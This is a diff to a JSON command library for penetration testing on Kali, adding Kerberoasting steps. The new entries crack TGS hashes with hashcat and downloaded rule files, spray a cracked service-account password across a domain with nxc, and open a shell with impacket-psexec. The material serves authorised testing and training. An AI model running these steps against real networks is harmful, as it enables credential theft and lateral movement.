@@ -22605,6 +22605,12 @@
     "env": "kali"
    },
    {
+    "cmd": "grep -oP '^\\$krb5tgs\\$23\\$\\*\\K[^\\$]+' kerberoast.txt",
+    "explanation": "See what's in the file first: lists every account the file has a hash for. Run it against --show after each rule pass to see which accounts are still left",
+    "section": "CRACK",
+    "env": "kali"
+   },
+   {
     "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
     "explanation": "Rockyou with best64 - the obvious mutations (Password1!, Summer2024). On this Kali the file is /usr/share/john/rules/best64.rule",
     "section": "CRACK",
@@ -22618,9 +22624,25 @@
    },
    {
     "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/OneRuleToRuleThemAll.rule",
-    "explanation": "Heaviest: OneRuleToRuleThemAll (52k rules, hashcat format, shipped in the john rules folder). Background it and work another path",
+    "explanation": "Heaviest: OneRuleToRuleThemAll (52k rules) - slow but broad. Kali's john package ships it in /usr/share/john/rules. Background it and work another path",
     "section": "CRACK",
     "env": "kali"
+   },
+   {
+    "cmd": "mkdir -p ~/rules && wget -qO ~/rules/OneRuleToRuleThemAll.rule https://raw.githubusercontent.com/NotSoSecure/password_cracking_rules/master/OneRuleToRuleThemAll.rule",
+    "explanation": "Download once, from the NotSoSecure repo",
+    "section": "CRACK",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "hashcat says the rule file does not exist (a Kali without it in /usr/share/john/rules)"
+   },
+   {
+    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r ~/rules/OneRuleToRuleThemAll.rule",
+    "explanation": "The same OneRule run from the downloaded copy - slow but broad",
+    "section": "CRACK",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "you downloaded it to ~/rules"
    },
    {
     "cmd": "hashcat -m 13100 kerberoast.txt --show",
@@ -22692,7 +22714,17 @@
     "cmd": "",
     "step": true,
     "section": "SERVICE ACCOUNT TYPES",
-    "explanation": "HTTP / web* → the IIS app-pool account, usually local admin on the web server. Spray it there: (Pwn3d!) means psexec"
+    "explanation": "HTTP / web* → IIS app-pool account, usually local admin on the web server. Spray it across the AD set (nxc smb -u <acc> -p <crack>); (Pwn3d!) means local admin → impacket-psexec <DOMAIN>/<acc>:'<crack>'@<ip> for a shell",
+    "links": [
+     [
+      "v3-ad-7",
+      "PsExec / WMI / WinRM"
+     ],
+     [
+      "v3-shell-3",
+      "Shells & Payloads"
+     ]
+    ]
    },
    {
     "cmd": "",
